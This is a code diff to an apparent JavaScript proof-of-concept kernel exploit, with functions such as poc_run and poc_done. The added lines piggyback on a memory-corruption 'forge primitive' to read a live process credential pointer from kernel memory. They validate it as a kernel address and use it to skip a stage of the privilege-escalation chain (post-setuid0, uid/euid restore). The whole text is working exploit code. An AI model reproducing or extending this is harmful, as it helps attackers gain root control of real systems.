@@ -837,6 +837,12 @@ function poc_run() {
         const cur = read_buffer(q.srcBuf, P722_SZ);
         const np = new Uint8Array(P722_SZ); np.set(cur, 0);
         for (let i = 0; i < 4; i++) p722PutU64(np, q.slotOffs[36 + i], BigInt.asUintN(64, q.copyPTEAddr + BigInt(i * 4) - 0xbcn));
+        // Piggyback live-cred capture: slots 38/39 (cpRd2/cpRd3 are otherwise discarded) read
+        // proc+0x40/0x44 while the forge primitive is still live (pre-remap, post-setuid0).
+        if (q.curProc !== 0n) {
+          p722PutU64(np, q.slotOffs[38], BigInt.asUintN(64, q.curProc + 0x40n - 0xbcn));
+          p722PutU64(np, q.slotOffs[39], BigInt.asUintN(64, q.curProc + 0x44n - 0xbcn));
+        }
         write_buffer(q.srcBuf, np);
       } catch (e) {}
       p722PushSrc(q, calls, q.srcBuf, 'cp');
@@ -1573,6 +1579,14 @@ function poc_done() {
       let b = null;
       try { b = read_memory(q.drOut, 16, 'P722CP'); } catch (e) {}
       const cp = b ? p722U64(b, 0) : 0n;
+      if (b && !q.liveCredOk) {
+        try {
+          const lc = BigInt(p722U32(b, 8) >>> 0) | (BigInt(p722U32(b, 12) >>> 0) << 32n);
+          if (lc >= 0xffff800000000000n && lc < 0xffffffffffffffffn && (lc & 7n) === 0n) {
+            q.liveCred = lc; q.liveCredOk = true;
+          }
+        } catch (e) {}
+      }
       q.copyLeafVal = cp;
       q.copyPhys = cp & 0x000ffffffffff000n;
       q.copyOk = (cp !== 0n && (cp & 1n) !== 0n && q.copyPhys !== 0n);
@@ -1634,7 +1648,7 @@ function poc_done() {
         p722Sync('P722R', `alias=${q.dmapAlias.toString(16)}|restore=${rs},${rw},${rs2},${rr},${rcw},${rcr},${rsub},${rslp}|restoreOk=${restoreOk ? 1 : 0}|uidR=${uidR}|euidR=${euidR}|gidR=${gidR}|egidR=${egidR}|rootFinal=${q.dbgRootFinal ? 1 : 0}|err=${err}`);
       }
       if (ph === 'verify' && q.verifyOk && !q.jitDone && q.credOk && q.hitFd >= 0 && q.twentyTwo && q.curProc !== 0n && q.vmspace !== 0n) {
-        q.jxStep = ''; q.phase = 'jit_cred';
+        q.jxStep = ''; q.phase = q.liveCredOk ? 'jit_read' : 'jit_cred';
       } else {
         q.phase = 'cleanup';
       }
